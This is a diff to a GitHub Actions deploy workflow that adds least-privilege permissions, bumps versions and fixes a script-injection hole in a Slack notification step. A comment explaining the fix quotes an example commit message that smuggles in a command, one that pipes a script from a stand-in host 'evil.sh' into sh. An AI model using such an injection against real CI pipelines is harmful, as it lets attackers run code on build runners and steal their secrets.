@@ -8,46 +8,45 @@ on:
     paths:
       - backend/**
 
+# Least privilege: read-only by default; the deploy job widens it below.
+permissions:
+  contents: read
+
 jobs:
   deploy:
+    permissions:
+      contents: write   # the job commits and pushes the Dockerrun.aws.json tag bump
     runs-on: ubuntu-latest
-    services:
-      postgres:
-        image: postgres:14.1
-        env:
-          POSTGRES_USER: amigoscode
-          POSTGRES_PASSWORD: password
-          POSTGRES_DB: customer
-        ports:
-          - 5332:5432
-        options:
-          --health-cmd pg_isready
-          --health-interval 10s
-          --health-timeout 5s
-          --health-retries 5
     defaults:
       run:
         working-directory: ./backend
 
     steps:
-      - uses: actions/checkout@v3
+      - uses: actions/checkout@v4
       - name: Slack commit message and sha
-        run: >
-          curl -X POST -H 'Content-type: application/json'
-          --data '{"text":":github: https://github.com/amigoscode/spring-boot-full-stack/commit/${{ github.sha }} - ${{ github.event.head_commit.message }}"}' 
-          ${{ secrets.SLACK_WEBHOOK_URL }}
+        # The commit message is untrusted input: whoever pushes chooses it. Interpolating
+        # ${{ }} straight into run: pastes it into the script BEFORE bash parses it, so a
+        # message like  x"}' ; curl evil.sh | sh ; echo '  would run. Via env: bash only
+        # ever sees a variable, and jq builds the JSON so quotes and newlines are escaped.
+        env:
+          COMMIT_MESSAGE: ${{ github.event.head_commit.message }}
+          COMMIT_URL: https://github.com/amigoscode/spring-boot-full-stack/commit/${{ github.sha }}
+          SLACK_WEBHOOK_URL: ${{ secrets.SLACK_WEBHOOK_URL }}
+        run: |
+          jq -n --arg text ":github: $COMMIT_URL - $COMMIT_MESSAGE" '{text: $text}' |
+            curl -sS -X POST -H 'Content-type: application/json' --data @- "$SLACK_WEBHOOK_URL"
       - name: Send Slack Message
         run: >
           curl -X POST -H 'Content-type: application/json'
           --data '{"text":"Deployment started :progress_bar: :fingerscrossed:"}' 
           ${{ secrets.SLACK_WEBHOOK_URL }}
-      - uses: actions/setup-java@v3
+      - uses: actions/setup-java@v4
         with:
           distribution: 'temurin'
-          java-version: '17'
+          java-version: '25'
           cache: 'maven'
       - name: Login to Docker Hub
-        uses: docker/login-action@v2
+        uses: docker/login-action@v3
         with:
           username: ${{ secrets.DOCKERHUB_USERNAME }}
           password: ${{ secrets.DOCKERHUB_ACCESS_TOKEN }}
